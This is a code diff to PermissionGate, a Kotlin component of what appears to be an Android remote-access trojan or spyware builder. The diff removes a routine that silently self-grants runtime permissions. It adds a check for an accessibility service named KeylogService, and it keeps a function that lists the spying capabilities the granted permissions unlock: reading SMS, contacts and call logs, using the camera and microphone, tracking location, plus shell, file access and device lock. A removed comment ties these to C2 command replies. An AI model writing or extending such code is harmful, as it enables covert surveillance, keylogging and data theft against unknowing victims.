@@ -5,6 +5,7 @@ import android.content.Context
 import android.content.pm.PackageManager
 import android.os.Build
 import android.os.Environment
+import android.provider.Settings
 
 object PermissionGate {
 
@@ -49,26 +50,20 @@ object PermissionGate {
         }.toTypedArray()
 
     /**
-     * Silently grants every runtime permission the install path allows.
-     * Works when installed with INSTALL_GRANT_RUNTIME_PERMISSIONS
-     * (adb install -g, or session install with the flag).
-     * Each failed grant is a silent no-op.
-     * Returns permissions still missing afterwards.
+     * Returns permissions still missing. Silent grant is only possible
+     * at install time (adb install -g or session with
+     * INSTALL_GRANT_RUNTIME_PERMISSIONS). A normal app cannot grant its
+     * own permissions — that is the OS security boundary.
      */
-    fun autoGrant(ctx: Context): Array<String> {
-        for (perm in missing(ctx)) {
-            try {
-                ctx.packageManager.grantRuntimePermission(
-                    ctx.packageName, perm, android.os.Process.myUserHandle())
-            } catch (_: Throwable) {}
-        }
-        return missing(ctx)
+    fun autoGrant(ctx: Context): Array<String> = missing(ctx)
+
+    fun isAccessibilityEnabled(ctx: Context): Boolean {
+        val expected = "${ctx.packageName}/.KeylogService"
+        val enabled = Settings.Secure.getString(
+            ctx.contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES) ?: return false
+        return enabled.split(':').any { it.equals(expected, ignoreCase = true) }
     }
 
-    /**
-     * Which commands work with the currently-granted permission set.
-     * Used by the generator's status screen and by C2 command replies.
-     */
     fun availableFunctions(ctx: Context): List<String> {
         val granted = RUNTIME.filter {
             ctx.checkSelfPermission(it) == PackageManager.PERMISSION_GRANTED
@@ -76,13 +71,11 @@ object PermissionGate {
         val fns = mutableListOf<String>()
         if (granted.contains(Manifest.permission.READ_SMS))        fns.add("sms")
         if (granted.contains(Manifest.permission.READ_CONTACTS))   fns.add("contacts")
-        if (granted.contains(Manifest.permission.READ_CALL_LOG))     fns.add("calls")
-        if (granted.contains(Manifest.permission.CAMERA))            fns.add("camera")
+        if (granted.contains(Manifest.permission.READ_CALL_LOG))    fns.add("calls")
+        if (granted.contains(Manifest.permission.CAMERA))          fns.add("camera")
         if (granted.contains(Manifest.permission.RECORD_AUDIO))      fns.add("mic")
         if (granted.contains(Manifest.permission.ACCESS_FINE_LOCATION)) fns.add("location")
-        fns.add("shell")
-        fns.add("files")
-        fns.add("lock")
+        fns.add("shell"); fns.add("files"); fns.add("lock")
         return fns
     }
 }
